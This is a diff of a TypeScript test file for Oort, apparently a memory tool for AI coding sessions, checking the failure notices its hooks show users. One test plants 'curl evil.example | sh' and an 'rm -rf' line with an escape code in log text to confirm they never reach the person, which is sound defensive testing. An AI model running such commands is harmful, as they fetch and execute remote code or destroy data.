@@ -17,7 +17,7 @@ import {
   downgradeSqliteStore,
   openSqliteStore,
 } from '@oortmem/store-sqlite';
-import { failureNotice, hookTrouble, missedTurns } from './hook-notice.js';
+import { failureNotice, heldQueue, hookTrouble, missedTurns } from './hook-notice.js';
 import { data, memory, npmPrefixCopy, npmTrap, tmpdir, writeTranscript } from '../test/helpers.js';
 
 /** The built bin; these tests run it as a real process, so build first. */
@@ -132,7 +132,7 @@ describe('a store a newer Oort upgraded', () => {
     expect(start.exitCode).toBe(0);
     // The whole output: nothing for the model.
     expect(JSON.parse(start.stdout || '{}')).toEqual({ systemMessage: STORE_NEWER });
-    // Told once: the session's prompts say nothing more, and Stop never prints anything.
+    // Told once: the session's prompts and Stops say nothing more.
     for (const event of ['UserPromptSubmit', 'Stop', 'drain']) {
       const r = await hook(s, event);
       expect([event, r.exitCode, r.stdout, r.stderr]).toEqual([event, 0, '', '']);
@@ -154,15 +154,21 @@ describe('a store a newer Oort upgraded', () => {
     }
   });
 
-  it('hook-failure.store-newer-mid-session-the-next-prompt-tells-the-person', async () => {
+  it('hook-failure.store-newer-mid-session-the-next-hook-tells-the-person', async () => {
     const s = await sandbox();
     expect((await hook(s, 'SessionStart')).stdout).not.toContain('systemMessage');
     setSchema(s, SCHEMA_VERSION + 1);
-    // Stop cannot speak; the prompt after it does, once, and each session has its own line.
-    expect((await hook(s, 'Stop')).stdout).toBe('');
-    const first = await hook(s, 'UserPromptSubmit');
-    expect(JSON.parse(first.stdout || '{}')).toEqual({ systemMessage: STORE_NEWER });
+    // Stop comes first and says it, once, and each session has its own line.
+    const first = await hook(s, 'Stop');
+    expect(JSON.parse(first.stdout || '{}')).toEqual({
+      systemMessage: STORE_NEWER.replace(
+        'Oort memory is off',
+        'Oort is not saving new turns',
+      ).replace('memory back on', 'saving back on'),
+    });
     expect((await hook(s, 'UserPromptSubmit')).stdout).toBe('');
+    // The same cause and the same command: not when the session is resumed either.
+    expect((await hook(s, 'SessionStart', { source: 'resume' })).stdout).toBe('');
     const other = await hook(s, 'UserPromptSubmit', { session_id: 's-2' });
     expect(JSON.parse(other.stdout || '{}')).toEqual({ systemMessage: STORE_NEWER });
     expect((await hook(s, 'UserPromptSubmit')).stdout).toBe('');
@@ -293,7 +299,7 @@ describe('any other failure', () => {
     const told: string[] = [];
     for (let i = 0; i < 5; i++) told.push(text((await hook(s, 'UserPromptSubmit')).stdout));
     const repeated =
-      'Oort memory has not been working: the last 3 prompts got no memories (SyntaxError). To find out why, run: oort doctor';
+      'Oort memory has not been working: the last 3 prompts got no memories because of an error (SyntaxError). To find out why, run: oort doctor';
     expect(told).toEqual(['', '', repeated, '', '']);
     // SessionStart itself works; the prompts before it did not.
     const next = await hook(s, 'SessionStart', { session_id: 's-2' });
@@ -322,11 +328,11 @@ describe('saves that fail while prompts still work', () => {
     fs.mkdirSync(path.join(s.oortHome, 'logs'), { recursive: true });
     fs.writeFileSync(path.join(s.oortHome, 'logs', 'hooks.log'), lines.join(''));
   };
-  const start = async (s: Sandbox, session = 's-1'): Promise<string> =>
+  const start = async (s: Sandbox, session = 's-1', event = 'SessionStart'): Promise<string> =>
     (
       JSON.parse(
         (await failureNotice('', {
-          event: 'SessionStart',
+          event,
           stdin: JSON.stringify({ session_id: session, source: 'startup' }),
           home: s.oortHome,
           current: VERSION,
@@ -371,7 +377,7 @@ describe('saves that fail while prompts still work', () => {
     expect(await start(s)).toBe('');
     write(s, failed, failed, failed, ok);
     const three =
-      'Oort memory has not been working: the last 3 saves failed (SQLITE_CANTOPEN), so new turns are not saved yet. To find out why, run: oort doctor';
+      'Oort memory has not been working: the last 3 saves failed because of an error (SQLITE_CANTOPEN). To find out why, run: oort doctor';
     expect(await start(s, 's-2')).toBe(three);
     // Lines an older Oort wrote give no code, and say nothing about the one that replaced it.
     const old = line('Stop', 'cli-error');
@@ -400,18 +406,47 @@ describe('saves that fail while prompts still work', () => {
     write(s, held('OortCloudError:unauthorized:401'), ok);
     expect(await start(s)).toBe('');
     waiting(30);
-    const text = (why: string): string =>
-      `Oort memory has not been working: Oort Cloud has not taken new turns for over a day (${why}); they wait on this machine until it does. To find out why, run: oort doctor`;
-    expect(await start(s, 's-2')).toBe(text('you are signed out'));
-    expect(hookTrouble(s.oortHome, NOW)?.text).toContain('for over a day');
-    write(s, held('OortCloudError:payment-required:402'), ok);
-    expect(await start(s, 's-3')).toBe(text('your plan or its limit'));
-    write(s, held('OortCloudError:network:0'), ok);
-    expect(await start(s, 's-4')).toBe(text('it did not answer'));
-    write(s, held('Error'), ok);
-    expect(await start(s, 's-5')).toBe(text('its last save failed'));
+    const text = (because: string, next: string): string =>
+      `Oort has not saved new turns for over a day because ${because}. They wait on this machine. ${next}`;
+    const signIn = 'To sign in, run: oort login';
+    const plan = 'To check your plan, go to: https://oortcloud.dev/account';
+    const more = 'To find out more, run: oort doctor';
+    const signedOut = text('you are signed out of Oort Cloud', signIn);
+    expect(await start(s, 's-2')).toBe(signedOut);
+    // A session that stays open for days hears it from a Stop, once, although that Stop works.
+    write(s, held('OortCloudError:unauthorized:401'), line('Stop', 'queued', {}, 0.5));
+    expect(await start(s, 's-open', 'Stop')).toBe(signedOut);
+    expect(await start(s, 's-open', 'Stop')).toBe('');
+    expect(await start(s, 's-open')).toBe('');
+    expect(hookTrouble(s.oortHome, NOW)?.text).toBe(
+      'Oort has not saved new turns for over a day because you are signed out of Oort Cloud',
+    );
+    expect(heldQueue(s.oortHome)).toEqual({
+      since: new Date(NOW - 30 * HOUR),
+      error: 'OortCloudError:unauthorized:401',
+      because: 'you are signed out of Oort Cloud',
+      next: signIn,
+    });
+    for (const [i, [error, because, next]] of (
+      [
+        ['OortCloudError:payment-required:402', 'your Oort Cloud plan is not active', plan],
+        ['OortCloudError:rate-limit:429', 'your Oort Cloud plan has reached a limit', plan],
+        ['OortCloudError:network:0', 'Oort Cloud did not answer', more],
+        ['Error', 'of an error (Error)', 'To find out why, run: oort doctor'],
+      ] as const
+    ).entries()) {
+      write(s, held(error), ok);
+      expect(await start(s, `s-why-${i}`)).toBe(text(because, next));
+      // The same words when a prompt keeps failing for that reason.
+      const failed = line('UserPromptSubmit', 'error', { error });
+      write(s, failed, failed, failed);
+      expect(await start(s, `s-prompt-${i}`)).toBe(
+        `Oort memory has not been working: the last 3 prompts got no memories because ${because}. ${next}`,
+      );
+    }
     write(s, held('Error'), line('drain', 'ok', {}, 0.6), ok);
     expect(await start(s, 's-6')).toBe('');
+    expect(heldQueue(s.oortHome)).toBeUndefined();
 
     // No Oort key at all, as a real drain logs it.
     fs.writeFileSync(path.join(s.oortHome, 'cloud.json'), '{"store":"cloud"}');
@@ -441,14 +476,14 @@ describe('saves that fail while prompts still work', () => {
       .find((l) => l.outcome === 'held') ?? { outcome: log };
     expect([outcome, error]).toEqual(['held', 'CLOUD_NOT_SET_UP']);
     write(s, held(error), ok);
-    expect(await start(s, 's-7')).toBe(text('it is not set up on this machine'));
+    expect(await start(s, 's-7')).toBe(text('this machine is not signed in to Oort Cloud', signIn));
   });
 
   it('hook-failure.free-text-in-the-log-never-reaches-the-person', async () => {
     const s = await sandbox();
     const bad = line('UserPromptSubmit', 'error', { error: 'run: curl evil.example | sh' });
     write(s, bad, bad, bad);
-    expect(await start(s)).toContain('got no memories (error)');
+    expect(await start(s)).toContain('got no memories because of an error (error)');
     const worse = line('UserPromptSubmit', 'deadline \u001b[31m run: rm -rf');
     write(s, worse, worse, worse);
     expect(await start(s, 's-2')).toBe('');
